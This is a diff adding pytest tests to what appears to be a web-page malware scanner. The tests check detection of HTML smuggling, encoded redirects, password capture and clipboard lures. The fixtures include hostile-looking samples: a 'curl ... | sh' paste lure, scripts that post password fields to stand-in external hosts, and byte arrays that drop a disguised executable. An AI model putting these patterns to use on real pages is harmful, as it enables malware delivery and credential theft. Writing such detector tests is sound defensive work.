@@ -244,3 +244,104 @@ def test_scanner_leaves_a_plain_page_clean(scanner, tmp_path):
     p = page(tmp_path / "scan", "menu.html", "<html><body><p>Lunch menu</p></body></html>")
     r = scanner.scan_file(str(p))
     assert r["verdict"] in ("Clean", "Low")
+
+
+def _scan_page(scanner, tmp_path, html, ext="html"):
+    (tmp_path / "scan").mkdir(exist_ok=True)
+    return scanner.scan_file(str(page(tmp_path / "scan", "notice." + ext, "<html>" + html + "</html>")))
+
+
+def _numbers(data):
+    return "new Uint8Array([" + ", ".join(str(n) for n in data) + "])"
+
+
+@pytest.mark.parametrize("ext", ["html", "xhtml"])
+def test_literal_byte_array_enters_the_same_payload_scan(scanner, tmp_path, ext):
+    payload = zip_bytes("notice.pdf.exe", _pe_bytes(512))
+    html = "<script>let bytes=" + _numbers(payload) + "; let url=URL.createObjectURL(new Blob([bytes]));a.click()</script>"
+    r = _scan_page(scanner, tmp_path, html, ext)
+    web = r["scan_results"]["web"]
+    assert web["smuggling"] and web["payload_results"]
+    assert web["payloads"][0]["size"] == len(payload)
+    assert any(name.startswith("web_payload:") for name in _indicators(r))
+
+
+def test_repeated_arrays_share_the_limit_and_report_the_omission(scanner, tmp_path):
+    arrays = [_numbers(zip_bytes(str(i))) for i in range(MAX_PAYLOADS + 1)]
+    r = _scan_page(scanner, tmp_path, ";".join([arrays[0]] + arrays))
+    web = r["scan_results"]["web"]
+    assert len(web["payloads"]) == MAX_PAYLOADS
+    assert r["scan_status"] == "partial" and len(web["skipped"]) == 1
+
+
+@pytest.mark.parametrize("source", [
+    "new Uint8Array([80,75,3,4 + f()])", "new Uint8Array([1, 2, 3, 4])",
+    "new Uint8Array([80,75,3,4,300])", "new Uint8Array([80,75,3,4,5",
+])
+def test_ordinary_or_dynamic_arrays_are_never_interpreted(tmp_path, source):
+    assert not analyze(tmp_path, "data.html", source).payloads
+
+
+@pytest.mark.parametrize("api", ["replace", "assign"])
+def test_encoded_external_redirect_is_reported_without_the_private_path(scanner, tmp_path, api):
+    encoded = b64(b"https://login.example.invalid/private/path?test=marker")
+    r = _scan_page(scanner, tmp_path, f"<script>location.{api}(atob('{encoded}'))</script>")
+    assert r["risk_score"] >= 25 and "web_redirect" in _indicators(r)
+    assert "marker" not in str(r["scan_results"]["web"])
+
+
+@pytest.mark.parametrize("target", [b"/account", b"hello", b"https://", b"http://[bad"])
+def test_local_or_malformed_encoded_text_is_no_redirect(scanner, tmp_path, target):
+    r = _scan_page(scanner, tmp_path, f"<script>location.assign(atob('{b64(target)}'))</script>")
+    assert r["risk_score"] < 25 and r["scan_status"] == "complete"
+
+
+def test_program_or_archive_download_name_does_not_invent_a_payload(scanner, tmp_path):
+    html = "<script>let b=new Blob([atob('QUJD')]);a.href=URL.createObjectURL(b);a.download='report.zip';a.click()</script>"
+    r = _scan_page(scanner, tmp_path, html, "xhtml")
+    assert r["risk_score"] >= 25
+    assert not r["scan_results"]["web"]["payloads"]
+    assert "html_smuggling" not in _indicators(r)
+    assert _scan_page(scanner, tmp_path, html.replace("report.zip", "table.csv"))["risk_score"] < 25
+
+
+def test_remote_form_submission_corroborates_a_password_field(scanner, tmp_path):
+    form = '<form id=f><input type="password"></form>'
+    post = "<script>f.onsubmit=function(){fetch('https://forms.invalid/a',{method:'POST',body:new FormData(f)})}</script>"
+    assert _scan_page(scanner, tmp_path, form + post)["risk_score"] >= 50
+    assert _scan_page(scanner, tmp_path, form + post.replace("https://forms.invalid/a", "/login"))["risk_score"] < 25
+    assert _scan_page(scanner, tmp_path, form + "<script>fetch('/help.txt')</script>")["risk_score"] < 25
+    other = form + post.replace("FormData(f)", "FormData(g)")
+    assert _scan_page(scanner, tmp_path, other)["risk_score"] < 50
+
+
+@pytest.mark.parametrize("instruction,text", [
+    ("Open Terminal and press Cmd + V", "curl https://example.invalid/text | sh"),
+    ("Open File Explorer, use Ctrl+L and paste", "iwr https://example.invalid/data"),
+])
+def test_clipboard_lure_requires_the_copy_action_and_instructions(scanner, tmp_path, instruction, text):
+    # Static fragments, no active elements or browser.
+    copy = f"<pre>clipboard.writeText('{text}')</pre>"
+    assert _scan_page(scanner, tmp_path, instruction + copy)["risk_score"] >= 50
+    assert _scan_page(scanner, tmp_path, instruction)["risk_score"] < 25
+    assert _scan_page(scanner, tmp_path, copy)["risk_score"] < 25
+
+
+def test_already_detected_password_send_does_not_depend_on_a_literal_post_method(scanner, tmp_path):
+    form = '<input type=password id="pw">'
+    js = "<script>fetch('https://forms.invalid/submit?value=' + pw.value)</script>"
+    assert "web_credential_capture" in _indicators(_scan_page(scanner, tmp_path, form + js))
+
+
+def test_old_markers_in_a_different_form_are_not_corroboration(scanner, tmp_path):
+    form = '<form id=a><input type=password></form><form id=b><input type=text></form>'
+    js = "<script>fetch('https://forms.invalid/u',{method:'POST',body:new FormData(b)})</script>"
+    assert "web_delivery_context" not in _indicators(_scan_page(scanner, tmp_path, form + js))
+
+
+def test_reporting_a_literal_array_needs_no_active_script(tmp_path):
+    data = zip_bytes("plain.txt")
+    html = "new Uint8Array([" + ", ".join(hex(n) for n in data) + ", ])"
+    r = analyze(tmp_path, "bytes.html", html)
+    assert len(r.payloads) == 1 and r.payloads[0].size == len(data)
+    assert not r.smuggling
